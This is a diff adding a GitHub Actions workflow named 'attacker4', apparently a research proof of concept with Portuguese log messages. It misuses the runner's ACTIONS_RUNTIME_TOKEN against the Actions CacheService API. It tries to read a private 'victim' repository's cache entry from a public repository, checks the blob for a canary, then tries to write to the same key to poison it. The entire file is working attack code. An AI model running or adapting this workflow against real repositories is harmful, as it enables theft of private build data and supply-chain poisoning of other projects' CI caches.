@@ -1,0 +1,37 @@
+name: attacker4
+on: [push]
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/github-script@v7
+        with:
+          script: |
+            const t = process.env.ACTIONS_RUNTIME_TOKEN;
+            const ru = (process.env.ACTIONS_RESULTS_URL || '').replace(/\/$/, '');
+            const KEY = 'xrepo-f766d8ed', V = 'b'.repeat(64);
+            const call = async (svc, m, body) => {
+              const r = await fetch(`${ru}/twirp/github.actions.results.api.v1.${svc}/${m}`, {
+                method: 'POST',
+                headers: { Authorization: 'Bearer ' + t, 'Content-Type': 'application/json' },
+                body: JSON.stringify(body),
+              });
+              return { status: r.status, txt: await r.text() };
+            };
+            core.info('=== eu, repo PUBLICO, pedindo a entrada que o repo PRIVADO gravou ===');
+            let r = await call('CacheService', 'GetCacheEntryDownloadURL', { key: KEY, restore_keys: [], version: V });
+            core.info('download da chave da vitima -> ' + r.status + ' ' + r.txt.slice(0, 260));
+            const j = JSON.parse(r.txt);
+            if (j.ok && j.signed_download_url) {
+              const d = await fetch(j.signed_download_url);
+              const body = await d.text();
+              core.info('LEITURA DO BLOB -> ' + d.status + ' contem canario? ' + /CANARIO-CACHE-CRUZADO/.test(body) + ' | ' + body.slice(0, 80));
+            }
+            core.info('=== e se eu GRAVAR na mesma chave (envenenamento)? ===');
+            r = await call('CacheService', 'CreateCacheEntry', { key: KEY, version: V });
+            core.info('CreateCacheEntry na chave da vitima -> ' + r.status + ' ' + r.txt.slice(0, 200));
+            core.info('=== controle positivo: minha propria chave nova ===');
+            r = await call('CacheService', 'CreateCacheEntry', { key: 'minha-f766d8ed', version: V });
+            core.info('minha chave -> ' + r.status + ' ' + r.txt.slice(0, 120));
